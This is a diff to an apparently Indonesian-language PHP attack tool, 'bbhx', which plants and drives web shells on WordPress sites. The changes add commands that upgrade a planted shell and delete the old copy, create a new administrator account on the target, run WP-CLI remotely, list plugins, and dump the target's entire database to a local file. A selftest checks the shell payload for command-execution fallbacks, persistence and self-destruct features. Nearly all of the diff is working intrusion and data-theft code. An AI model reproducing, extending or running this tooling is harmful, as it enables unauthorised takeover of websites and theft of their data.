@@ -192,17 +192,33 @@ function cmd_shell(Http $h, array $opts) {
     if (!empty($shell['user'])) say(col('   user : ', 'br'), $shell['user'], 'w');
     $si = shell_quick_info($h, $shell['url']);
     if ($si) {
-        say(col('   info : ', 'br'), 'PHP ' . ($si['php'] ?? '?') . ' | ' . ($si['user'] ?? '?') . ' | WP ' . (($si['wp_version'] ?? '') ?: '?') . ' | ' . ($si['sapi'] ?? '?'), 'w');
+        say(col('   info : ', 'br'), shell_info_line($si), 'w');
         record('shell_info', $si);
     }
     dim('pakai: ' . $shell['url'] . '?bbhx=<command>');
-    dim('panel: ' . shell_url_action($shell['url'], 'panel'));
+    $pkey = (string) ($shell['key'] ?? shell_state_key($h, $shell['url']));
+    dim('panel: ' . shell_url_action($shell['url'], 'panel', ['k' => $pkey]));
     dim('info : ' . shell_url_action($shell['url'], 'info'));
+    if ($si && (int) ($si['shell_version'] ?? 2) < 3) dim('upgrade ke shell v3: php bbhx.php -u ' . $h->base . ' upgrade');
     dim('atau : php bbhx.php -u ' . $h->base . ' cmd --cmd "whoami"');
     record('shell', $shell);
 }
 
-/** info singkat shell v2 (null kalau shell lama / bukan JSON). */
+/** satu baris ringkas info shell (dipakai cmd_shell / cmd_exploit). */
+function shell_info_line(array $si) {
+    return 'PHP ' . ($si['php'] ?? '?') . ' | ' . ($si['user'] ?? '?') . ' | WP ' . (($si['wp_version'] ?? '') ?: '?') . ' | ' . ($si['sapi'] ?? '?')
+        . ' | shell v' . (int) ($si['shell_version'] ?? 2) . (!empty($si['exec_engine']) ? ' (' . $si['exec_engine'] . ')' : '');
+}
+
+/** kunci panel shell v3: --key, atau dari state kalau URL-nya cocok. */
+function shell_state_key(Http $h, $shellUrl, array $opts = []) {
+    if (!empty($opts['key'])) return (string) $opts['key'];
+    $st = load_state($h->base);
+    if (($st['shell']['url'] ?? '') === $shellUrl && !empty($st['shell']['key'])) return (string) $st['shell']['key'];
+    return '';
+}
+
+/** info singkat shell v2/v3 (null kalau shell lama / bukan JSON). */
 function shell_quick_info(Http $h, $shellUrl) {
     $r = $h->request(shell_url_action($shellUrl, 'info'));
     $j = json_decode($r['body'], true);
@@ -249,11 +265,13 @@ function cmd_exploit(Http $h, array $opts) {
     ok($shell['url'] . '  [' . $shell['type'] . ']');
     $si = shell_quick_info($h, $shell['url']);
     if ($si) {
-        say(col('   info : ', 'br'), 'PHP ' . ($si['php'] ?? '?') . ' | ' . ($si['user'] ?? '?') . ' | WP ' . (($si['wp_version'] ?? '') ?: '?') . ' | ' . ($si['sapi'] ?? '?'), 'w');
+        say(col('   info : ', 'br'), shell_info_line($si), 'w');
         record('shell_info', $si);
     }
     dim('pakai: ' . $shell['url'] . '?bbhx=<command>');
-    dim('panel: ' . shell_url_action($shell['url'], 'panel'));
+    $pkey = (string) ($shell['key'] ?? shell_state_key($h, $shell['url']));
+    dim('panel: ' . shell_url_action($shell['url'], 'panel', ['k' => $pkey]));
+    if ($si && (int) ($si['shell_version'] ?? 2) < 3) dim('upgrade ke shell v3: php bbhx.php -u ' . $h->base . ' upgrade');
     record('shell', $shell);
 }
 
@@ -289,17 +307,26 @@ function print_table_rows(array $cols, array $rows, array $clip = []) {
 function cmd_panel(Http $h, array $opts) {
     $shellUrl = shell_resolve($h, $opts);
     if (!$shellUrl) { bad('shell belum dapat (kasih -U/-P atau plugin vulnerable)'); record('panel', null); exit(1); }
-    $panel = shell_url_action($shellUrl, 'panel');
+    $key = shell_state_key($h, $shellUrl, $opts);
+    $panel = shell_url_action($shellUrl, 'panel', ['k' => $key]);
     $r = $h->request($panel);
-    $up = $r['code'] === 200 && has($r['body'], 'bbhx panel') && has($r['body'], 'bbhx=cmd');
+    $up = $r['code'] === 200 && has($r['body'], 'bbhx panel') && has($r['body'], "U('cmd')");
     head('PANEL');
-    if ($up) ok('panel aktif: ' . $panel);
-    else {
-        warn('panel tidak merespons seperti shell v2 (code ' . $r['code'] . ') — shell lama?');
-        dim('pasang ulang shell v2: action shell / exploit');
+    if ($up) {
+        ok('panel aktif: ' . $panel);
+        if ($key !== '') dim('kunci panel (k): ' . $key . ' — URL tanpa k = 403');
+    } else {
+        if ($r['code'] === 403) {
+            warn('panel butuh kunci (k) — shell v3 menolak tanpa k (403)');
+            if ($key === '') dim('kasih --key <kunci> (kunci ada di payload shell / state waktu pasang) atau pakai --shell-url + state yang sama');
+            else dim('kunci dari state/--key tidak cocok dengan yang tertanam di payload');
+        } else {
+            warn('panel tidak merespons seperti shell v2/v3 (code ' . $r['code'] . ') — shell lama?');
+            dim('pasang ulang / upgrade: action shell, exploit, atau upgrade');
+        }
     }
     dim('tab: terminal (cmd), files (ls/read/write/upload/download/rm/mkdir/rename/chmod), database (sql), PHP (php), info');
-    record('panel', ['url' => $panel, 'ok' => $up]);
+    record('panel', ['url' => $panel, 'ok' => $up, 'key_required' => $r['code'] === 403]);
 }
 
 function cmd_info(Http $h, array $opts) {
@@ -320,6 +347,7 @@ function cmd_info(Http $h, array $opts) {
     say(col('   user     : ', 'br'), ($i['user'] ?? '?') . ' | cwd ' . ($i['cwd'] ?? '?'), 'w');
     say(col('   server   : ', 'br'), ($i['server'] ?? '?') . ' | doc_root ' . ($i['doc_root'] ?? '?'), 'w');
     say(col('   self     : ', 'br'), ($i['self'] ?? '?') . ' -> ' . ($i['self_url'] ?? '?'), 'w');
+    say(col('   shell    : ', 'br'), 'v' . (int) ($i['shell_version'] ?? 2) . ' | exec_engine=' . (($i['exec_engine'] ?? '') ?: '-') . ' | panel_key=' . (!empty($i['key_required']) ? 'ya' : 'tidak'), 'w');
     $ext = [];
     foreach ((array) ($i['ext'] ?? []) as $k => $v) if ($v) $ext[] = $k;
     say(col('   ext      : ', 'br'), implode(', ', $ext) . ' | disable_functions=' . (($i['disable_functions'] ?? '') !== '' ? $i['disable_functions'] : '(kosong)'), 'w');
@@ -431,6 +459,188 @@ function cmd_sql(Http $h, array $opts) {
     record('sql', ['query' => $q, 'result' => $j]);
 }
 
+/** URL absolut untuk file baru di folder yang sama dengan shell (fallback upgrade). */
+function shell_sibling_url($shellUrl, $basename) {
+    $pu = parse_url($shellUrl);
+    if (!is_array($pu) || empty($pu['host'])) return '';
+    $origin = ($pu['scheme'] ?? 'http') . '://' . $pu['host'] . (isset($pu['port']) ? ':' . $pu['port'] : '');
+    $dir = rtrim(str_replace('\\', '/', dirname($pu['path'] ?? '/')), '/');
+    return $origin . $dir . '/' . $basename;
+}
+
+/** upgrade shell lama (v1/v2) di target jadi shell v3: tulis ulang payload ke file shell sendiri + state baru (kunci baru). */
+function cmd_upgrade(Http $h, array $opts) {
+    $shellUrl = shell_resolve($h, $opts);
+    if (!$shellUrl) { bad('shell belum dapat (kasih -U/-P atau plugin vulnerable)'); record('upgrade', null); exit(1); }
+    $si = shell_quick_info($h, $shellUrl);
+    if (!$si) {
+        bad('shell tidak merespons ?bbhx=info (shell v1) — tidak bisa upgrade lewat write');
+        dim('pasang ulang: action shell / exploit (atau pakai jalur editor)');
+        record('upgrade', null);
+        exit(1);
+    }
+    $ver = (int) ($si['shell_version'] ?? 2);
+    $st = load_state($h->base);
+    $oldKey = (string) ($opts['key'] ?? '');
+    if ($oldKey === '' && ($st['shell']['url'] ?? '') === $shellUrl) $oldKey = (string) ($st['shell']['key'] ?? '');
+    head('UPGRADE');
+    if ($ver >= 3 && empty($opts['force'])) {
+        ok('shell sudah v' . $ver . ' (tidak perlu upgrade; --force buat tulis ulang + kunci baru)');
+        if ($oldKey !== '') dim('panel: ' . shell_url_action($shellUrl, 'panel', ['k' => $oldKey]));
+        record('upgrade', ['url' => $shellUrl, 'from' => $ver, 'to' => $ver, 'changed' => false]);
+        return;
+    }
+    $self = (string) ($si['self'] ?? '');
+    if ($self === '') { bad('path shell (self) tidak ada di info — tidak bisa upgrade'); record('upgrade', null); exit(1); }
+    $key = shell_key();
+    $payload = shell_code($key);
+    $len = strlen($payload);
+    info('shell v' . $ver . ' -> v3: ' . $self . ' (' . $len . ' byte)');
+
+    // 1) tulis ulang file shell sendiri (write base64 form POST)
+    $r = $h->request(shell_url_action($shellUrl, 'write', ['f' => $self]), ['d' => base64_encode($payload)]);
+    $j = json_decode($r['body'], true);
+    if (!is_array($j) || empty($j['ok']) || (int) ($j['bytes'] ?? 0) !== $len) {
+        warn('tulis in-place gagal: ' . (is_array($j) && isset($j['error']) ? $j['error'] : 'code ' . $r['code'] . ' ' . substr(trim($r['body']), 0, 120)));
+    }
+    $si2 = shell_quick_info($h, $shellUrl);
+    if ($si2 && (int) ($si2['shell_version'] ?? 0) >= 3 && verify_shell($h, $shellUrl)) {
+        $shell = ['url' => $shellUrl, 'type' => ($st['shell']['type'] ?? 'upgraded'), 'user' => ($st['shell']['user'] ?? null), 'key' => $key, 'sv' => 3];
+        save_state($h->base, ['shell' => $shell]);
+        ok('upgrade OK: shell v3 aktif (exec_engine=' . (($si2['exec_engine'] ?? '') ?: '-') . ')');
+        dim('panel: ' . shell_url_action($shellUrl, 'panel', ['k' => $key]));
+        record('upgrade', ['url' => $shellUrl, 'from' => $ver, 'to' => 3, 'changed' => true, 'in_place' => true]);
+        return;
+    }
+    if ($si2 && verify_shell($h, $shellUrl)) {
+        warn('file sudah ditulis tapi shell masih melaporkan v' . (int) ($si2['shell_version'] ?? 0) . ' (opcache? coba lagi / fallback file baru)');
+    }
+
+    // 2) fallback: tulis shell v3 sebagai file baru di folder yang sama
+    $name = 'bbhx-' . bin2hex(random_bytes(4)) . '.php';
+    $newPath = rtrim(str_replace('\\', '/', dirname($self)), '/') . '/' . $name;
+    $newUrl = shell_sibling_url($shellUrl, $name);
+    if ($newUrl === '') { bad('upgrade gagal: tidak bisa susun URL file baru'); record('upgrade', null); exit(1); }
+    info('fallback: tulis shell v3 baru di ' . $newPath);
+    $r2 = $h->request(shell_url_action($shellUrl, 'write', ['f' => $newPath]), ['d' => base64_encode($payload)]);
+    $j2 = json_decode($r2['body'], true);
+    if (!is_array($j2) || empty($j2['ok'])) {
+        bad('upgrade gagal: ' . (is_array($j2) && isset($j2['error']) ? $j2['error'] : 'code ' . $r2['code'] . ' ' . substr(trim($r2['body']), 0, 120)));
+        record('upgrade', null);
+        exit(1);
+    }
+    $si3 = shell_quick_info($h, $newUrl);
+    if (!$si3 || (int) ($si3['shell_version'] ?? 0) < 3 || !verify_shell($h, $newUrl)) {
+        bad('upgrade gagal: shell baru di ' . $newUrl . ' tidak merespons sebagai v3 (file .php tidak dieksekusi di folder itu?)');
+        dim('file baru: ' . $newPath . ' — hapus manual kalau tidak dipakai');
+        record('upgrade', ['url' => $shellUrl, 'fallback_file' => $newPath, 'changed' => false]);
+        exit(1);
+    }
+    $shell = ['url' => $newUrl, 'type' => ($st['shell']['type'] ?? 'upgraded') . ' [upgrade]', 'user' => ($st['shell']['user'] ?? null), 'key' => $key, 'sv' => 3];
+    save_state($h->base, ['shell' => $shell]);
+    ok('upgrade OK: shell v3 aktif di ' . $newUrl . ' (exec_engine=' . (($si3['exec_engine'] ?? '') ?: '-') . ')');
+    dim('panel: ' . shell_url_action($newUrl, 'panel', ['k' => $key]));
+    $rm = $h->request(shell_url_action($newUrl, 'rm', ['f' => $self]));
+    $jr = json_decode($rm['body'], true);
+    if (is_array($jr) && !empty($jr['ok'])) dim('shell lama dihapus: ' . $self);
+    else warn('shell lama tidak terhapus otomatis: ' . $self . ' (hapus manual)');
+    record('upgrade', ['url' => $newUrl, 'old_url' => $shellUrl, 'from' => $ver, 'to' => 3, 'changed' => true, 'in_place' => false]);
+}
+
+/** bikin user WP (default administrator) lewat wp_insert_user di shell v3. */
+function cmd_wpadmin(Http $h, array $opts) {
+    $shellUrl = shell_resolve($h, $opts);
+    if (!$shellUrl) { bad('shell belum dapat (kasih -U/-P atau plugin vulnerable)'); record('wpadmin', null); exit(1); }
+    $u = trim((string) ($opts['wp_user'] ?? ''));
+    if ($u === '') $u = 'bbhx_' . bin2hex(random_bytes(3));
+    $p = (string) ($opts['wp_pass'] ?? '');
+    if ($p === '') $p = bin2hex(random_bytes(8));
+    $e = trim((string) ($opts['wp_email'] ?? ''));
+    $role = trim((string) ($opts['wp_role'] ?? 'administrator'));
+    if ($role === '') $role = 'administrator';
+    $r = $h->request(shell_url_action($shellUrl, 'wpadmin'), ['u' => $u, 'p' => $p, 'e' => $e, 'role' => $role]);
+    $j = json_decode($r['body'], true);
+    head('WPADMIN: ' . $u);
+    if (!is_array($j)) {
+        bad('respons bukan JSON (code ' . $r['code'] . '): ' . substr(trim($r['body']), 0, 120));
+        dim('wpadmin butuh shell v3; upgrade dulu: action upgrade');
+        record('wpadmin', null);
+        exit(1);
+    }
+    if (empty($j['ok'])) { bad('gagal bikin admin: ' . ($j['error'] ?? '?')); record('wpadmin', $j); exit(1); }
+    ok('user dibuat: #' . ($j['id'] ?? '?') . ' ' . ($j['user_login'] ?? $u) . ' <' . ($j['user_email'] ?? '') . '> role=' . implode(',', (array) ($j['roles'] ?? [])));
+    say(col('   login : ', 'br'), $u . ' / ' . $p, 'w');
+    dim('login: ' . $h->base . '/wp-login.php');
+    record('wpadmin', ['id' => $j['id'] ?? null, 'user_login' => $j['user_login'] ?? $u, 'user_pass' => $p, 'user_email' => $j['user_email'] ?? $e, 'roles' => $j['roles'] ?? [], 'url' => $shellUrl]);
+}
+
+/** daftar plugin WP + status aktif lewat shell v3 (get_plugins + active_plugins). */
+function cmd_wpplugins(Http $h, array $opts) {
+    $shellUrl = shell_resolve($h, $opts);
+    if (!$shellUrl) { bad('shell belum dapat (kasih -U/-P atau plugin vulnerable)'); record('wpplugins', null); exit(1); }
+    $r = $h->request(shell_url_action($shellUrl, 'wpplugins'));
+    $j = json_decode($r['body'], true);
+    head('WP PLUGINS');
+    if (!is_array($j) || empty($j['ok'])) {
+        bad('wpplugins gagal (code ' . $r['code'] . '): ' . (is_array($j) && isset($j['error']) ? $j['error'] : substr(trim($r['body']), 0, 120)));
+        if (!is_array($j)) dim('wpplugins butuh shell v3; upgrade dulu: action upgrade');
+        record('wpplugins', is_array($j) ? $j : null);
+        exit(1);
+    }
+    $rows = [];
+    foreach ((array) ($j['items'] ?? []) as $it) {
+        $rows[] = [(!empty($it['active']) ? '*' : ' '), (string) ($it['name'] ?? ''), (string) ($it['version'] ?? ''), (string) ($it['file'] ?? '')];
+    }
+    print_table_rows(['A', 'NAME', 'VERSION', 'FILE'], $rows, [1 => 44, 2 => 16, 3 => 64]);
+    dim(count($rows) . ' plugin(s) — * = aktif');
+    record('wpplugins', $j);
+}
+
+/** jalanin WP-CLI di target lewat shell v3 (wp di PATH / wp-cli.phar di docroot). */
+function cmd_wpcli(Http $h, array $opts) {
+    global $G;
+    $args = trim((string) ($opts['cmd'] ?? ''));
+    if ($args === '') { bad('pakai --cmd "plugin list"'); exit(1); }
+    $shellUrl = shell_resolve($h, $opts);
+    if (!$shellUrl) { bad('shell belum dapat (kasih -U/-P atau plugin vulnerable)'); record('wpcli', null); exit(1); }
+    $r = $h->request(shell_url_action($shellUrl, 'wpcli'), ['c' => $args]);
+    $j = json_decode($r['body'], true);
+    head('WPCLI: wp ' . $args);
+    if (!is_array($j)) {
+        bad('respons bukan JSON (code ' . $r['code'] . '): ' . substr(trim($r['body']), 0, 120));
+        dim('wpcli butuh shell v3; upgrade dulu: action upgrade');
+        record('wpcli', null);
+        exit(1);
+    }
+    if (empty($j['ok'])) { bad('wp-cli gagal: ' . ($j['error'] ?? '?')); record('wpcli', $j); exit(1); }
+    if (!$G['json']) fwrite(STDOUT, rtrim((string) ($j['output'] ?? '')) . PHP_EOL);
+    record('wpcli', ['args' => $args, 'cmd' => $j['cmd'] ?? '', 'output' => $j['output'] ?? '']);
+}
+
+/** dump database target (semua tabel / subset) ke file SQL lokal lewat shell v3. */
+function cmd_dump(Http $h, array $opts) {
+    $shellUrl = shell_resolve($h, $opts);
+    if (!$shellUrl) { bad('shell belum dapat (kasih -U/-P atau plugin vulnerable)'); record('dump', null); exit(1); }
+    $tables = trim((string) ($opts['tables'] ?? ''));
+    $out = ($opts['out'] !== null && $opts['out'] !== '') ? $opts['out']
+        : 'bbhx_dump_' . preg_replace('/[^a-zA-Z0-9]+/', '_', (string) parse_url($h->base, PHP_URL_HOST)) . '.sql';
+    $r = $h->request(shell_url_action($shellUrl, 'dump', ['t' => $tables]), null);
+    if ($r['code'] !== 200 || !starts_with($r['body'], '-- bbhx dump')) {
+        $j = json_decode($r['body'], true);
+        bad('dump gagal (code ' . $r['code'] . '): ' . (is_array($j) && isset($j['error']) ? $j['error'] : substr(trim($r['body']), 0, 140)));
+        if (!is_array($j)) dim('dump butuh shell v3; upgrade dulu: action upgrade');
+        record('dump', null);
+        exit(1);
+    }
+    $dir = dirname($out);
+    if ($dir !== '' && $dir !== '.' && !is_dir($dir)) @mkdir($dir, 0755, true);
+    $n = @file_put_contents($out, $r['body']);
+    if ($n === false) { bad('gagal tulis lokal: ' . $out); record('dump', null); exit(1); }
+    head('DUMP OK');
+    ok($out . ' (' . $n . ' bytes' . ($tables !== '' ? ', tabel: ' . $tables : '') . ')');
+    record('dump', ['local' => $out, 'bytes' => $n, 'tables' => $tables]);
+}
+
 function cmd_selftest() {
     head('SELFTEST');
     // 1) version compare
@@ -479,16 +689,27 @@ function cmd_selftest() {
         } else { $okZip = false; }
     }
     $okZip ? ok('plugin_zip_file OK (' . filesize($pz) . ' bytes, lint bersih)') : bad('plugin_zip_file');
-    // 6b) shell v2: penanda payload, helper URL, inject_snippet, runtime info+panel
+    // 6b) shell v3: penanda payload + kunci panel, helper URL, inject_snippet, runtime info/panel/403/raw cmd
     $sc = shell_code();
-    $okScV2 = has($sc, "if (\$act === 'panel')") && has($sc, 'function bbhx_s_exec(') && has($sc, "if (\$act === 'sql')")
-        && has($sc, "if (\$act === 'persist')") && has($sc, "if (\$act === 'selfdestruct')")
-        && has($sc, 'proc_open') && has($sc, '<title>bbhx panel</title>');
-    $okScV2 ? ok('shell_code v2 OK (panel, exec multi-fallback, ls/find/read/write/upload/rm, sql, php, persist, selfdestruct)')
-        : bad('shell_code v2: penanda payload hilang');
+    $kk = shell_key();
+    $okScV3 = has($sc, "define('BBHX_KEY', '" . $kk . "')") && !has($sc, '__BBHX_KEY__')
+        && has($sc, "'shell_version' => 3") && has($sc, "'key_required'")
+        && has($sc, 'function bbhx_s_exec(') && has($sc, 'proc_open') && has($sc, 'bbhx_s_exec_ffi') && has($sc, 'bbhx_s_exec_com')
+        && has($sc, "hash_equals((string) BBHX_KEY, bbhx_s_p('k'))")
+        && has($sc, "function U(q){return B+'?bbhx='+q+(K?'&k='+encodeURIComponent(K):'')}")
+        && has($sc, "if (\$act === 'panel')") && has($sc, "if (\$act === 'sql')") && has($sc, "if (\$act === 'persist')")
+        && has($sc, "if (\$act === 'selfdestruct')") && has($sc, "if (\$act === 'dump')") && has($sc, "if (\$act === 'wpadmin')")
+        && has($sc, "if (\$act === 'wpplugins')") && has($sc, "if (\$act === 'wpcli')")
+        && has($sc, '<title>bbhx panel</title>');
+    $okScV3 = $okScV3 && has(shell_code('kabc'), "define('BBHX_KEY', 'kabc')") && has(shell_code(''), "define('BBHX_KEY', '')");
+    $okScV3 ? ok('shell_code v3 OK (kunci panel, exec+ffi/com fallback, file ops, sql/dump, wpadmin/wpplugins/wpcli, persist, selfdestruct)')
+        : bad('shell_code v3: penanda payload hilang');
+    $stmp = shell_stamp(['url' => 'http://x/s.php'], 'kstamp');
+    ($stmp['key'] === 'kstamp' && $stmp['sv'] === 3) ? ok('shell_stamp OK (key + sv)') : bad('shell_stamp salah');
     $okUrlAct = shell_url_action('http://x/s.php', 'sql', ['q' => 'SELECT 1', 'x' => '']) === 'http://x/s.php?bbhx=sql&q=SELECT+1'
-        && shell_url_action('http://x/s.php?a=1', 'panel') === 'http://x/s.php?a=1&bbhx=panel';
-    $okUrlAct ? ok('shell_url_action OK (query builder ? / &)') : bad('shell_url_action salah');
+        && shell_url_action('http://x/s.php?a=1', 'panel') === 'http://x/s.php?a=1&bbhx=panel'
+        && shell_url_action('http://x/s.php', 'panel', ['k' => 'abc']) === 'http://x/s.php?bbhx=panel&k=abc';
+    $okUrlAct ? ok('shell_url_action OK (query builder ? / &, param k)') : bad('shell_url_action salah');
     $snip = editor_inline_snippet();
     $inj1 = inject_snippet("<?php\ndeclare(strict_types=1);\nfunction bbhx_keep_me() {}\n");
     $inj2 = inject_snippet("no php tag here");
@@ -516,12 +737,24 @@ function cmd_selftest() {
     exec(escapeshellarg(PHP_BINARY) . ' ' . escapeshellarg($run) . ' 2>&1', $oI, $rcI);
     $ji = json_decode(implode("\n", $oI), true);
     $mkRun(['bbhx' => 'panel']);
+    $oP0 = []; $rcP0 = 1;
+    exec(escapeshellarg(PHP_BINARY) . ' ' . escapeshellarg($run) . ' 2>&1', $oP0, $rcP0);
+    $ht0 = implode("\n", $oP0);
+    $mkRun(['bbhx' => 'panel', 'k' => $kk]);
     $oP = []; $rcP = 1;
     exec(escapeshellarg(PHP_BINARY) . ' ' . escapeshellarg($run) . ' 2>&1', $oP, $rcP);
     $ht = implode("\n", $oP);
-    $okRunV2 = is_array($ji) && !empty($ji['ok']) && ($ji['info']['php'] ?? '') === PHP_VERSION
-        && isset($ji['info']['disable_functions']) && $rcP === 0 && has($ht, '<title>bbhx panel</title>') && has($ht, 'bbhx=sql');
-    $okRunV2 ? ok('shell v2 runtime OK (info JSON + panel HTML)') : bad('shell v2 runtime: ' . substr(implode("\n", $oI), 0, 160));
+    $mkRun(['bbhx' => 'echo STS_V3_OK']);
+    $oC = []; $rcC = 1;
+    exec(escapeshellarg(PHP_BINARY) . ' ' . escapeshellarg($run) . ' 2>&1', $oC, $rcC);
+    $hc = trim(implode("\n", $oC));
+    $okRunV3 = is_array($ji) && !empty($ji['ok']) && ($ji['info']['php'] ?? '') === PHP_VERSION
+        && ($ji['info']['shell_version'] ?? 0) === 3 && ($ji['info']['key_required'] ?? 0) === 1
+        && !empty($ji['info']['exec_engine']) && array_key_exists('ffi', $ji['info']['ext'] ?? [])
+        && has($ht0, '403 Forbidden') && !has($ht0, '<title>bbhx panel</title>')
+        && $rcP === 0 && has($ht, '<title>bbhx panel</title>') && has($ht, "U('sql')") && has($ht, "var K='" . $kk . "'")
+        && $hc === 'STS_V3_OK';
+    $okRunV3 ? ok('shell v3 runtime OK (info shell_version=3 + panel 403 tanpa k + panel HTML dgn k + raw cmd tanpa k)') : bad('shell v3 runtime: ' . substr(implode("\n", $oI), 0, 160) . ' | panel0=' . substr($ht0, 0, 60) . ' | cmd=' . $hc);
     @unlink($run); @unlink($tmpPayload);
     // 7) revslider zip: cuma 1 entry revslider/<shell>
     $rz = revslider_zip_file('bbhx.php');
